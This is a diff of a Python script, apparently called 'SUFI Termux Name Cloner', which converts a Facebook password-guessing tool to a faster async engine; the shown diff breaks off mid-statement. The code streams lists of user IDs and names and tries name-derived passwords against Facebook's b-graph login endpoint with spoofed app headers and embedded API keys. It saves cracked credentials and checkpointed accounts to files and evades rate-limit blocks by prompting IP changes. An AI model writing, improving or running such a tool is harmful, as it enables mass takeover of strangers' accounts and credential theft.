@@ -1,38 +1,33 @@
 #!/usr/bin/env python3
 """
-SUFI Termux Name Cloner - single-session, Termux-friendly.
+SUFI Termux Name Cloner - single-session, async fast mode (same raw
+HTTP/1.1 keep-alive engine style as ROOH Lite engine, method A).
 
-Direct b-graph login using name-list passwords (same request/templates as
-ROOH Option 2). Uses the full names list, streams from the top until Ctrl+C
-or list end, writes hits to simpleok.txt / simplecp.txt, and at session end
-moves all used names to used_names.txt and removes them from names_full.txt.gz.
+- Streams the FULL names list from the top (no 50k cap).
+- Same name-based password templates and b-graph /auth/login request as ROOH.
+- Single fixed HUD line: Checked / Left / OK / CP / Speed.
+- Hits go to simpleok.txt / simplecp.txt.
+- On Ctrl+C / end: used names move to used_names.txt and are removed from
+  names_full.txt.gz.
 
-Install on Termux:
+Termux install:
   pkg install -y python git
-  pip install requests
 Run:
   python sufi_runner.py
 """
 
+import asyncio
 import gzip
 import json
 import os
-import random
 import re
+import shutil
 import signal
 import sys
-import threading
 import time
+import urllib.parse
 import uuid
-from concurrent.futures import ThreadPoolExecutor
 from pathlib import Path
-
-try:
-    import requests
-    from requests.adapters import HTTPAdapter
-except ImportError:
-    print("[!] Missing 'requests'. Run: pip install requests")
-    sys.exit(1)
 
 BASE_DIR = Path(__file__).resolve().parent
 FULL_FILE = BASE_DIR / "names_full.txt.gz"
@@ -45,42 +40,50 @@ USED_HEADER = "# Used names - appended by sufi_runner.py\n"
 
 ENDPOINT = os.environ.get("SUFI_ENDPOINT", "https://b-graph.facebook.com/auth/login")
 try:
-    WORKERS = max(1, min(100, int(os.environ.get("SUFI_WORKERS", "30"))))
+    WORKERS = max(1, min(120, int(os.environ.get("SUFI_WORKERS", "30"))))
 except Exception:
     WORKERS = 30
 try:
     BLOCK_PAUSE = max(0.0, float(os.environ.get("SUFI_BLOCK_PAUSE", "10")))
 except Exception:
     BLOCK_PAUSE = 10.0
+REQUEST_TIMEOUT = 8.0
 
-IPHONE_UAS = [
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_3 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.3 Mobile/15E148 Safari/604.1",
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2.1 Mobile/15E148 Safari/604.1",
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_2 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.2 Mobile/15E148 Safari/604.1",
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_1_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.1.1 Mobile/15E148 Safari/604.1",
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 18_0_1 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/18.0.1 Mobile/15E148 Safari/604.1",
-    "Mozilla/5.0 (iPhone; CPU iPhone OS 17_7 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.7 Mobile/15E148 Safari/604.1",
-]
+BGRAPH_HEADERS = {
+    "Host": "graph.facebook.com",
+    "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0.0.0 Safari/537.36",
+    "Content-Type": "application/x-www-form-urlencoded",
+    "X-FB-Net-HNI": "25227",
+    "X-FB-SIM-HNI": "29752",
+    "X-FB-Connection-Type": "MOBILE.LTE",
+    "X-Tigon-Is-Retry": "False",
+    "x-fb-session-id": "nid=jiZ+yNNBgbwC;pid=Main;tid=132;",
+    "x-fb-device-group": "5120",
+    "X-FB-Friendly-Name": "ViewerReactionsMutation",
+    "X-FB-Request-Analytics-Tags": "graphservice",
+    "X-FB-HTTP-Engine": "Liger",
+    "X-FB-Client-IP": "True",
+    "X-FB-Server-Cluster": "True",
+    "x-fb-connection-token": "d29d67d37eca387482a8a5b740f84f62",
+    "Accept-Encoding": "identity",
+    "Connection": "keep-alive",
+}
 
-STOP = threading.Event()
-THREAD_LOCAL = threading.local()
-
-USED_LOCK = threading.Lock()
+# Run state (single event loop, no threads/locks needed)
+STOP = False
+PRODUCER_DONE = False
+BLOCK_UNTIL = 0.0
 USED_ROWS = []
 USED_UIDS = set()
-
-STATS_LOCK = threading.Lock()
 STATS = {
     "checked": 0, "ok": 0, "cp": 0, "err": 0, "blk": 0,
     "speed": 0.0, "peak": 0.0, "t0": 0.0, "last_t": 0.0, "last_checked": 0,
 }
-
-COUNT_LOCK = threading.Lock()
-COUNTERS = {"outstanding": 0}
-
-FILE_LOCK = threading.Lock()
-BLOCK_LOCK = threading.Lock()
-BLOCK_UNTIL = 0.0
+SSL_CTX = None
+EP_HOST = ""
+EP_PORT = 443
+EP_PATH = "/auth/login"
+EP_SSL = True
 
 
 # ---------------------------------------------------------------------------
@@ -220,7 +223,6 @@ def rewrite_full_with_restore(used_rows):
 
 def load_state():
     ensure_files()
-
     pending = read_rows(PENDING_FILE)
     if pending:
         print("[i] Recovering last run's pending removals...", flush=True)
@@ -327,38 +329,6 @@ def first_list_row():
     return None
 
 
-# ---------------------------------------------------------------------------
-# b-graph request + classification
-# ---------------------------------------------------------------------------
-def _is_email_confirm_error(err_obj):
-    try:
-        if not isinstance(err_obj, dict):
-            return False
-        msg = str(err_obj.get("message", "") or "").lower()
-        sub = err_obj.get("error_subcode")
-        if str(sub) == "1348058":
-            return True
-        if "confirm" in msg and ("e-mail" in msg or "email" in msg):
-            return True
-    except Exception:
-        pass
-    return False
-
-
-def _is_cp_error(err_obj):
-    try:
-        if not isinstance(err_obj, dict):
-            return False
-        msg = str(err_obj.get("message", "") or "").lower()
-        if "www.facebook.com" not in msg:
-            return False
-        if _is_email_confirm_error(err_obj):
-            return False
-        return True
-    except Exception:
-        return False
-
-
 def creationyear(uid):
     if len(uid) == 15:
         if uid.startswith(("1000000000", "100000000", "10000000", "1000000",
@@ -404,181 +374,319 @@ def creationyear(uid):
     return "Unknown"
 
 
-class Hud:
+# ---------------------------------------------------------------------------
+# Raw async HTTP/1.1 keep-alive client (same style as ROOH Lite engine)
+# ---------------------------------------------------------------------------
+async def _http1_exchange(reader, writer, method, path, body=b"", headers=None, timeout=9.0):
+    hdrs = dict(headers or {})
+    hdr_lines = [f"{method} {path} HTTP/1.1"]
+    for k, v in hdrs.items():
+        hdr_lines.append(f"{k}: {v}")
+    low_keys = {k.lower() for k in hdrs}
+    if "accept-encoding" not in low_keys:
+        hdr_lines.append("Accept-Encoding: identity")
+    if "connection" not in low_keys:
+        hdr_lines.append("Connection: keep-alive")
+    if body:
+        hdr_lines.append(f"Content-Length: {len(body)}")
+    raw_req = ("\r\n".join(hdr_lines) + "\r\n\r\n").encode("ascii") + body
+
+    writer.write(raw_req)
+    await asyncio.wait_for(writer.drain(), timeout=timeout)
+    raw_hdr = await asyncio.wait_for(reader.readuntil(b"\r\n\r\n"), timeout=timeout)
+
+    lines = raw_hdr.decode("latin-1", errors="replace").split("\r\n")
+    parts = lines[0].split(" ", 2)
+    status = int(parts[1]) if len(parts) > 1 and parts[1].isdigit() else 0
+    resp_hdrs = {}
+    for ln in lines[1:]:
+        if ":" in ln:
+            k, v = ln.split(":", 1)
+            resp_hdrs[k.strip().lower()] = v.strip()
+
+    should_close = resp_hdrs.get("connection", "").lower() == "close"
+    if "chunked" in resp_hdrs.get("transfer-encoding", "").lower():
+        chunks = []
+        while True:
+            sz_raw = await asyncio.wait_for(reader.readline(), timeout=timeout)
+            sz_tok = sz_raw.split(b";", 1)[0].strip()
+            sz = int(sz_tok, 16)
+            if sz == 0:
+                while await asyncio.wait_for(reader.readline(), timeout=timeout) != b"\r\n":
+                    pass
+                break
+            chunks.append(await asyncio.wait_for(reader.readexactly(sz), timeout=timeout))
+            await asyncio.wait_for(reader.readexactly(2), timeout=timeout)
+        resp_bytes = b"".join(chunks)
+    elif "content-length" in resp_hdrs:
+        clen = int(resp_hdrs["content-length"] or "0")
+        resp_bytes = await asyncio.wait_for(reader.readexactly(clen), timeout=timeout) if clen > 0 else b""
+    else:
+        resp_bytes = await asyncio.wait_for(reader.read(65536), timeout=timeout)
+        should_close = True
+
+    if "gzip" in resp_hdrs.get("content-encoding", "").lower() and resp_bytes:
+        try:
+            resp_bytes = gzip.decompress(resp_bytes)
+        except Exception:
+            pass
+
+    return status, resp_hdrs, resp_bytes.decode("utf-8", errors="replace"), should_close
+
+
+class BGraphClient:
     def __init__(self):
-        self.lock = threading.Lock()
+        self.reader = None
+        self.writer = None
 
-    def status(self, initial_remaining):
-        with USED_LOCK:
-            used = len(USED_ROWS)
-        now = time.time()
-        with STATS_LOCK:
-            dt = now - STATS["last_t"]
-            if dt >= 0.2:
-                inst = (STATS["checked"] - STATS["last_checked"]) / dt
-                STATS["speed"] = inst
-                STATS["last_checked"] = STATS["checked"]
-                STATS["last_t"] = now
-                if inst > STATS["peak"]:
-                    STATS["peak"] = inst
-            checked = STATS["checked"]
-            ok, cp, err, blk = STATS["ok"], STATS["cp"], STATS["err"], STATS["blk"]
-            speed, peak = STATS["speed"], STATS["peak"]
-        left = max(0, initial_remaining - used)
-        msg = (
-            f"\r\033[K\033[1;32mOK:{ok:,}\033[0m | \033[1;33mCP:{cp:,}\033[0m | "
-            f"\033[1;33mSpeed:{speed:.1f}/s (Pk:{peak:.1f}/s)\033[0m | "
-            f"\033[1;37mChecked:{checked:,}\033[0m | "
-            f"\033[1;36mLeft:{left:,}\033[0m | "
-            f"\033[1;31mErr:{err:,} Blk:{blk:,}\033[0m"
-        )
-        with self.lock:
-            sys.stdout.write(msg)
-            sys.stdout.flush()
+    def close(self):
+        w = self.writer
+        self.reader = None
+        self.writer = None
+        if w is not None:
+            try:
+                w.close()
+            except Exception:
+                pass
 
-    def line(self, text):
-        with self.lock:
-            sys.stdout.write("\r\033[K" + text + "\n")
-            sys.stdout.flush()
+    def _alive(self):
+        w = self.writer
+        if self.reader is None or w is None or w.is_closing():
+            return False
+        try:
+            if w.transport is not None and w.transport.is_closing():
+                return False
+        except Exception:
+            pass
+        return True
+
+    async def _ensure(self, timeout=8.0):
+        if self._alive():
+            return
+        self.close()
+        if EP_SSL:
+            reader, writer = await asyncio.wait_for(
+                asyncio.open_connection(EP_HOST, EP_PORT, ssl=SSL_CTX, server_hostname=EP_HOST),
+                timeout=timeout,
+            )
+        else:
+            reader, writer = await asyncio.wait_for(
+                asyncio.open_connection(EP_HOST, EP_PORT),
+                timeout=timeout,
+            )
+        self.reader = reader
+        self.writer = writer
+
+    async def request(self, path, body, headers, timeout=REQUEST_TIMEOUT):
+        await self._ensure(timeout=min(8.0, timeout))
+        try:
+            _, _, txt, should_close = await _http1_exchange(
+                self.reader, self.writer, "POST", path,
+                body=body, headers=headers, timeout=timeout
+            )
+        except Exception:
+            self.close()
+            raise
+        if should_close:
+            self.close()
+        return txt
 
 
-HUD = Hud()
+# ---------------------------------------------------------------------------
+# HUD (single fixed line, no scrolling)
+# ---------------------------------------------------------------------------
+def _hud_line_text(left):
+    now = time.time()
+    dt = now - STATS["last_t"]
+    if dt >= 0.2:
+        inst = (STATS["checked"] - STATS["last_checked"]) / dt
+        STATS["speed"] = inst
+        STATS["last_checked"] = STATS["checked"]
+        STATS["last_t"] = now
+        if inst > STATS["peak"]:
+            STATS["peak"] = inst
+
+    checked = STATS["checked"]
+    ok, cp, err, blk = STATS["ok"], STATS["cp"], STATS["err"], STATS["blk"]
+    speed, peak = STATS["speed"], STATS["peak"]
+    cols = shutil.get_terminal_size((60, 20)).columns
+
+    candidates = [
+        (f"Checked:{checked:,} | Left:{left:,} | OK:{ok:,} | CP:{cp:,} | "
+         f"Speed:{speed:.1f}/s (Pk:{peak:.1f}/s) | Err:{err:,} Blk:{blk:,}"),
+        (f"Checked:{checked:,} | Left:{left:,} | OK:{ok:,} | CP:{cp:,} | Speed:{speed:.1f}/s"),
+        f"Checked:{checked:,} Left:{left:,} OK:{ok:,} CP:{cp:,} {speed:.0f}/s",
+        f"Chk:{checked:,} Left:{left:,} OK:{ok:,} CP:{cp:,} {speed:.0f}/s",
+        f"Ck:{checked:,} L:{left:,} O:{ok:,} P:{cp:,} {speed:.0f}/s",
+    ]
+    msg = candidates[-1]
+    for c in candidates:
+        if len(c) <= cols - 1:
+            msg = c
+            break
+    return msg
+
+
+def render_hud(state_remaining):
+    left = max(0, state_remaining - len(USED_ROWS))
+    msg = _hud_line_text(left)
+    sys.stdout.write("\r\033[K" + msg)
+    sys.stdout.flush()
+
+
+def hud_line(text):
+    sys.stdout.write("\r\033[K" + text + "\n")
+    sys.stdout.flush()
+
+
+async def hud_loop(state, done_event):
+    while not done_event.is_set():
+        render_hud(state["remaining"])
+        try:
+            await asyncio.wait_for(done_event.wait(), timeout=0.25)
+        except asyncio.TimeoutError:
+            pass
+
+
+# ---------------------------------------------------------------------------
+# Request classification
+# ---------------------------------------------------------------------------
+def _is_email_confirm_error(err_obj):
+    try:
+        if not isinstance(err_obj, dict):
+            return False
+        msg = str(err_obj.get("message", "") or "").lower()
+        sub = err_obj.get("error_subcode")
+        if str(sub) == "1348058":
+            return True
+        if "confirm" in msg and ("e-mail" in msg or "email" in msg):
+            return True
+    except Exception:
+        pass
+    return False
+
+
+def _is_cp_error(err_obj):
+    try:
+        if not isinstance(err_obj, dict):
+            return False
+        msg = str(err_obj.get("message", "") or "").lower()
+        if "www.facebook.com" not in msg:
+            return False
+        if _is_email_confirm_error(err_obj):
+            return False
+        return True
+    except Exception:
+        return False
 
 
 def note_block():
     global BLOCK_UNTIL
     now = time.time()
-    with BLOCK_LOCK:
-        first = now >= BLOCK_UNTIL
-        BLOCK_UNTIL = max(BLOCK_UNTIL, now + BLOCK_PAUSE)
+    first = now >= BLOCK_UNTIL
+    BLOCK_UNTIL = max(BLOCK_UNTIL, now + BLOCK_PAUSE)
     if first and BLOCK_PAUSE > 0:
-        HUD.line(f"[BLOCK] IP hot/blocked - toggle airplane ON/OFF now "
+        hud_line(f"[BLOCK] IP hot/blocked - toggle airplane ON/OFF now "
                  f"(auto-resume in {BLOCK_PAUSE:g}s)")
 
 
-def wait_if_paused():
-    while not STOP.is_set():
-        with BLOCK_LOCK:
-            rem = BLOCK_UNTIL - time.time()
+async def wait_if_paused_async():
+    while not STOP:
+        rem = BLOCK_UNTIL - time.time()
         if rem <= 0:
             return True
-        time.sleep(min(0.25, rem))
+        await asyncio.sleep(min(0.25, rem))
     return False
 
 
-def get_session():
-    s = getattr(THREAD_LOCAL, "session", None)
-    if s is None:
-        s = requests.Session()
-        s.trust_env = False
-        adapter = HTTPAdapter(pool_connections=4, pool_maxsize=4)
-        s.mount("https://", adapter)
-        s.mount("http://", adapter)
-        THREAD_LOCAL.session = s
-    s.cookies.clear()
-    return s
-
-
 def save_simple(path, uid, pw):
-    with FILE_LOCK:
-        with open(path, "a", encoding="utf-8", newline="\n") as f:
-            f.write(f"{uid}|{pw}\n")
-            f.flush()
+    with open(path, "a", encoding="utf-8", newline="\n") as f:
+        f.write(f"{uid}|{pw}\n")
+        f.flush()
 
 
-def process_uid(row, templates):
+def make_body(uid, pw):
+    return urllib.parse.urlencode({
+        "adid": str(uuid.uuid4()), "format": "json",
+        "device_id": str(uuid.uuid4()), "cpl": "true",
+        "family_device_id": str(uuid.uuid4()),
+        "credentials_type": "device_based_login_password",
+        "error_detail_type": "button_with_disabled",
+        "source": "device_based_login", "email": str(uid),
+        "password": str(pw),
+        "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
+        "generate_session_cookies": "1", "meta_inf_fbmeta": "",
+        "advertiser_id": str(uuid.uuid4()),
+        "currently_logged_in_userid": "0", "locale": "en_US",
+        "client_country_code": "US", "method": "auth.login",
+        "fb_api_req_friendly_name": "authenticate",
+        "fb_api_caller_class": "com.facebook.account.login.protocol.Fb4aAuthHandler",
+        "api_key": "882a8490361da98702bf97a021ddc14d",
+    }).encode("utf-8")
+
+
+async def process_uid_async(row, templates, cli):
+    """Returns (completed, counted_as_checked)."""
     uid, first, last = row
     passwords = build_passwords_from_templates(first, last, templates)
     if not passwords:
-        return False
+        return True, False
 
     real_reply = False
-    session = get_session()
     for pw in passwords:
-        if STOP.is_set():
-            return real_reply
-        if not wait_if_paused():
-            return real_reply
+        if STOP:
+            return False, real_reply
+        if not await wait_if_paused_async():
+            return False, real_reply
 
-        resp = None
-        while not STOP.is_set():
-            if not wait_if_paused():
-                return real_reply
+        res = None
+        net_counted = False
+        while not STOP:
+            if not await wait_if_paused_async():
+                return False, real_reply
             try:
-                data = {
-                    "adid": str(uuid.uuid4()), "format": "json",
-                    "device_id": str(uuid.uuid4()), "cpl": "true",
-                    "family_device_id": str(uuid.uuid4()),
-                    "credentials_type": "device_based_login_password",
-                    "error_detail_type": "button_with_disabled",
-                    "source": "device_based_login", "email": str(uid),
-                    "password": str(pw),
-                    "access_token": "350685531728|62f8ce9f74b12f84c123cc23437a4a32",
-                    "generate_session_cookies": "1", "meta_inf_fbmeta": "",
-                    "advertiser_id": str(uuid.uuid4()),
-                    "currently_logged_in_userid": "0", "locale": "en_US",
-                    "client_country_code": "US", "method": "auth.login",
-                    "fb_api_req_friendly_name": "authenticate",
-                    "fb_api_caller_class": "com.facebook.account.login.protocol.Fb4aAuthHandler",
-                    "api_key": "882a8490361da98702bf97a021ddc14d",
-                }
-                headers = {
-                    "User-Agent": random.choice(IPHONE_UAS),
-                    "Content-Type": "application/x-www-form-urlencoded",
-                    "Host": "graph.facebook.com",
-                    "X-FB-Net-HNI": "25227", "X-FB-SIM-HNI": "29752",
-                    "X-FB-Connection-Type": "MOBILE.LTE", "X-Tigon-Is-Retry": "False",
-                    "x-fb-session-id": "nid=jiZ+yNNBgbwC;pid=Main;tid=132;",
-                    "x-fb-device-group": "5120",
-                    "X-FB-Friendly-Name": "ViewerReactionsMutation",
-                    "X-FB-Request-Analytics-Tags": "graphservice",
-                    "X-FB-HTTP-Engine": "Liger", "X-FB-Client-IP": "True",
-                    "X-FB-Server-Cluster": "True",
-                    "x-fb-connection-token": "d29d67d37eca387482a8a5b740f84f62",
-                }
-                resp = session.post(
-                    ENDPOINT, data=data, headers=headers,
-                    allow_redirects=False, timeout=8
-                )
+                body = make_body(uid, pw)
+                txt = await cli.request(EP_PATH, body, BGRAPH_HEADERS, timeout=REQUEST_TIMEOUT)
+                try:
+                    res = json.loads(txt)
+                except Exception:
+                    STATS["err"] += 1
+                    res = None
                 break
+            except asyncio.CancelledError:
+                raise
             except Exception:
-                # Airplane mode / no network: wait and retry the same password.
-                session.cookies.clear()
-                if STOP.is_set():
-                    return real_reply
-                time.sleep(1.0)
+                cli.close()
+                if not net_counted:
+                    STATS["err"] += 1
+                    net_counted = True
+                if STOP:
+                    return False, real_reply
+                await asyncio.sleep(0.4)
 
-        if resp is None or STOP.is_set():
-            return real_reply
-
-        try:
-            res = resp.json()
-        except Exception:
-            with STATS_LOCK:
-                STATS["err"] += 1
-            return real_reply
+        if STOP:
+            return False, real_reply
+        if res is None:
+            return True, real_reply
 
         real_reply = True
         if isinstance(res, dict) and "session_key" in res:
             save_simple(OK_FILE, uid, pw)
-            with STATS_LOCK:
-                STATS["ok"] += 1
-            HUD.line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
-            return True
+            STATS["ok"] += 1
+            hud_line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
+            return True, True
 
         err_obj = res.get("error", {}) if isinstance(res, dict) else {}
         if _is_email_confirm_error(err_obj):
             save_simple(OK_FILE, uid, pw)
-            with STATS_LOCK:
-                STATS["ok"] += 1
-            HUD.line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
-            return True
+            STATS["ok"] += 1
+            hud_line(f"\033[1;32m[OK]\033[0m (SUFI-NAME) = {uid} = {pw} = {creationyear(uid)}")
+            return True, True
         if _is_cp_error(err_obj):
             save_simple(CP_FILE, uid, pw)
-            with STATS_LOCK:
-                STATS["cp"] += 1
-            HUD.line(f"\033[1;31m[CP]\033[0m (SUFI-NAME CP) = {uid} = {pw} = {creationyear(uid)}")
-            return True
+            STATS["cp"] += 1
+            hud_line(f"\033[1;31m[CP]\033[0m (SUFI-NAME CP) = {uid} = {pw} = {creationyear(uid)}")
+            return True, True
 
         err_msg = str(err_obj.get("message", "") or "")
         err_low = err_msg.lower()
@@ -588,50 +696,120 @@ def process_uid(row, templates):
             tok in err_low for tok in
             ("temporarily blocked", "too many", "calls to this api", "please try again later")
         ):
-            with STATS_LOCK:
-                STATS["blk"] += 1
+            STATS["blk"] += 1
             note_block()
-            return True
+            return True, False
 
         if err_code == 405 or "abusive" in err_low or "disallowed" in err_low:
-            with STATS_LOCK:
-                STATS["blk"] += 1
+            STATS["blk"] += 1
             note_block()
-            return True
+            return True, False
 
         if err_code == 400 or "invalid username or email" in err_low \
                 or "doesn't appear to belong" in err_low \
                 or "does not appear to belong" in err_low:
-            return True  # UID does not exist -> skip remaining passwords
+            return True, True  # UID invalid -> stop passwords for this name
 
-        # 401 / invalid password / other -> try next password for this name
-    return real_reply
+        # 401 / wrong password / other -> next password template
+    return True, real_reply
 
 
 # ---------------------------------------------------------------------------
-# Session runner
+# Async session
 # ---------------------------------------------------------------------------
-def worker(row, templates, sem):
+async def producer_async(q):
+    global PRODUCER_DONE
+    i = 0
+    with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as f:
+        for raw in f:
+            if STOP:
+                break
+            row = parse_row(raw)
+            if not row:
+                continue
+            while not STOP:
+                try:
+                    q.put_nowait(row)
+                    break
+                except asyncio.QueueFull:
+                    await asyncio.sleep(0.02)
+            i += 1
+            if (i & 127) == 0:
+                await asyncio.sleep(0)
+    PRODUCER_DONE = True
+
+
+async def worker_async(q, templates, cli):
     try:
-        if STOP.is_set():
-            return
-        with USED_LOCK:
+        while not STOP:
+            try:
+                row = await asyncio.wait_for(q.get(), timeout=0.25)
+            except asyncio.TimeoutError:
+                if PRODUCER_DONE and q.empty():
+                    break
+                continue
+            if row is None:
+                break
+            if STOP:
+                break
             if row[0] in USED_UIDS:
-                return
-            USED_UIDS.add(row[0])
-            USED_ROWS.append(row)
-        if process_uid(row, templates):
-            with STATS_LOCK:
-                STATS["checked"] += 1
+                continue
+            completed, counted = await process_uid_async(row, templates, cli)
+            if completed:
+                USED_UIDS.add(row[0])
+                USED_ROWS.append(row)
+                if counted:
+                    STATS["checked"] += 1
+    except asyncio.CancelledError:
+        pass
     finally:
-        with COUNT_LOCK:
-            COUNTERS["outstanding"] -= 1
-        sem.release()
+        cli.close()
+
+
+async def stop_canceller(workers):
+    while not STOP:
+        await asyncio.sleep(0.05)
+    await asyncio.sleep(0.8)
+    for w in workers:
+        if not w.done():
+            w.cancel()
+
+
+async def run_session_async(state, templates):
+    global STOP, PRODUCER_DONE, BLOCK_UNTIL, USED_ROWS, USED_UIDS, STATS
+    STOP = False
+    PRODUCER_DONE = False
+    BLOCK_UNTIL = 0.0
+    USED_ROWS = []
+    USED_UIDS = set()
+    t0 = time.time()
+    STATS = {
+        "checked": 0, "ok": 0, "cp": 0, "err": 0, "blk": 0,
+        "speed": 0.0, "peak": 0.0, "t0": t0, "last_t": t0, "last_checked": 0,
+    }
+
+    done_event = asyncio.Event()
+    q = asyncio.Queue(maxsize=max(4, WORKERS * 2))
+    workers = [asyncio.create_task(worker_async(q, templates, BGraphClient()))
+               for _ in range(WORKERS)]
+    producer_task = asyncio.create_task(producer_async(q))
+    hud_task = asyncio.create_task(hud_loop(state, done_event))
+    stopper_task = asyncio.create_task(stop_canceller(workers))
+
+    try:
+        await asyncio.gather(producer_task, *workers, return_exceptions=True)
+    finally:
+        done_event.set()
+        stopper_task.cancel()
+        hud_task.cancel()
+        try:
+            await asyncio.gather(stopper_task, hud_task, return_exceptions=True)
+        except Exception:
+            pass
 
 
 def finalize_session(state):
-    with USED_LOCK:
-        rows = list(USED_ROWS)
+    rows = list(USED_ROWS)
     if not rows:
         return
     uids = {r[0] for r in rows}
@@ -644,7 +822,6 @@ def finalize_session(state):
             uf.write(line)
         pf.flush()
         uf.flush()
-
     remaining = rewrite_full_excluding(uids)
     clear_pending()
     state["remaining"] = remaining
@@ -652,7 +829,13 @@ def finalize_session(state):
     save_state(remaining, state["used"])
 
 
+def _on_sigint(signum, frame):
+    global STOP
+    STOP = True
+
+
 def run_tool(state):
+    global ENDPOINT, EP_HOST, EP_PORT, EP_PATH, EP_SSL, SSL_CTX
     mode_code, templates = prompt_name_password_templates()
 
     sample = first_list_row()
@@ -661,9 +844,18 @@ def run_tool(state):
         print(f"\n[+] Templates ({mode_code}) : {list(templates)}")
         print(f"[+] Sample {sample[0]} ({sample[1]} {sample[2]}) -> Passwords: {list(sample_pws)}")
 
-    print(f"[+] Names left in full list: {state['remaining']:,}")
-    print(f"[+] Workers: {WORKERS} | OK file: {OK_FILE.name} | CP file: {CP_FILE.name}")
-    print("[+] Auto-starting... Press Ctrl+C to stop and save the session.\n")
+    parsed = urllib.parse.urlsplit(ENDPOINT)
+    EP_SSL = (parsed.scheme or "https").lower() == "https"
+    EP_HOST = parsed.hostname or "b-graph.facebook.com"
+    EP_PORT = int(parsed.port or (443 if EP_SSL else 80))
+    EP_PATH = parsed.path or "/auth/login"
+    if parsed.query:
+        EP_PATH += "?" + parsed.query
+    SSL_CTX = __import__("ssl").create_default_context()
+
+    print(f"[+] Names left: {state['remaining']:,} | Workers: {WORKERS} (async fast mode)")
+    print(f"[+] OK -> {OK_FILE.name} | CP -> {CP_FILE.name}")
+    print("[+] Auto-starting... Ctrl+C stops & saves the session.\n")
 
     ensure_files()
     for p in (OK_FILE, CP_FILE):
@@ -672,106 +864,46 @@ def run_tool(state):
         except Exception:
             pass
 
-    STOP.clear()
-    with USED_LOCK:
-        USED_ROWS.clear()
-        USED_UIDS.clear()
-    t0 = time.time()
-    with STATS_LOCK:
-        STATS.update({
-            "checked": 0, "ok": 0, "cp": 0, "err": 0, "blk": 0,
-            "speed": 0.0, "peak": 0.0, "t0": t0, "last_t": t0, "last_checked": 0,
-        })
-    with COUNT_LOCK:
-        COUNTERS["outstanding"] = 0
-    global BLOCK_UNTIL
-    with BLOCK_LOCK:
-        BLOCK_UNTIL = 0.0
-
-    sem = threading.Semaphore(max(2, WORKERS * 2))
-    pool = ThreadPoolExecutor(max_workers=WORKERS)
-
-    interrupted = False
     old_sigint = signal.getsignal(signal.SIGINT)
 
-    try:
-        last_status = 0.0
-        with gzip.open(FULL_FILE, "rt", encoding="utf-8", errors="ignore") as f:
-            for raw in f:
-                if STOP.is_set():
-                    break
-                row = parse_row(raw)
-                if not row:
-                    continue
-
-                acquired = False
-                while not STOP.is_set():
-                    if sem.acquire(timeout=0.25):
-                        acquired = True
-                        break
-                    HUD.status(state["remaining"])
-
-                if STOP.is_set():
-                    if acquired:
-                        sem.release()
-                    break
-
-                with COUNT_LOCK:
-                    COUNTERS["outstanding"] += 1
-                pool.submit(worker, row, templates, sem)
-
-                now = time.time()
-                if now - last_status >= 0.3:
-                    HUD.status(state["remaining"])
-                    last_status = now
-    except KeyboardInterrupt:
-        interrupted = True
-        STOP.set()
-        HUD.line("\n[!] Ctrl+C - stopping, waiting for current requests...")
-    finally:
-        pool.shutdown(wait=False)
-        while True:
-            with COUNT_LOCK:
-                out = COUNTERS["outstanding"]
-            if out <= 0:
-                break
-            HUD.status(state["remaining"])
-            try:
-                time.sleep(0.2)
-            except KeyboardInterrupt:
-                STOP.set()
-                HUD.line("\n[!] Still stopping, saving used names...")
-
-        pool.shutdown(wait=True)
-
-        # Do not let a second Ctrl+C abort the save/move step.
+    async def _amain():
+        loop = asyncio.get_running_loop()
         try:
-            signal.signal(signal.SIGINT, signal.SIG_IGN)
+            loop.add_signal_handler(signal.SIGINT, _on_sigint)
+        except (NotImplementedError, RuntimeError):
+            signal.signal(signal.SIGINT, _on_sigint)
+        sys.stdout.write("\033[?25l")  # hide cursor
+        sys.stdout.flush()
+        try:
+            await run_session_async(state, templates)
+        finally:
+            sys.stdout.write("\033[?25h")
+            sys.stdout.flush()
+
+    try:
+        asyncio.run(_amain())
+    except KeyboardInterrupt:
+        STOP = True
+    finally:
+        try:
+            signal.signal(signal.SIGINT, old_sigint)
         except Exception:
             pass
-        try:
-            with USED_LOCK:
-                used_now = len(USED_ROWS)
-            with STATS_LOCK:
-                st = dict(STATS)
-            elapsed = max(0.001, time.time() - st["t0"])
-            avg_speed = st["checked"] / elapsed
-            peak_speed = max(st["peak"], avg_speed)
-            print()
-            if used_now:
-                finalize_session(state)
 
-            print(f"\n[?] NAME-LIST Stopped | Checked: {st['checked']:,} | OK: {st['ok']} "
-                  f"| CP: {st['cp']} | Err:{st['err']:,} Blk:{st['blk']:,} "
-                  f"| Avg: {avg_speed:.1f}/s | Peak: {peak_speed:.1f}/s")
-            print(f"    OK saved -> {OK_FILE.name} | CP saved -> {CP_FILE.name}")
-            print(f"    Session used -> {USED_FILE.name}: {used_now:,} | Names left: {state['remaining']:,}")
-        finally:
-            try:
-                signal.signal(signal.SIGINT, old_sigint)
-            except Exception:
-                pass
+    elapsed = max(0.001, time.time() - STATS["t0"])
+    avg_speed = STATS["checked"] / elapsed
+    peak_speed = max(STATS["peak"], avg_speed)
+    used_now = len(USED_ROWS)
 
+    print()
+    if used_now:
+        finalize_session(state)
+
+    print(f"\n[?] NAME-LIST Stopped | Checked: {STATS['checked']:,} | OK: {STATS['ok']} "
+          f"| CP: {STATS['cp']} | Err:{STATS['err']:,} Blk:{STATS['blk']:,} "
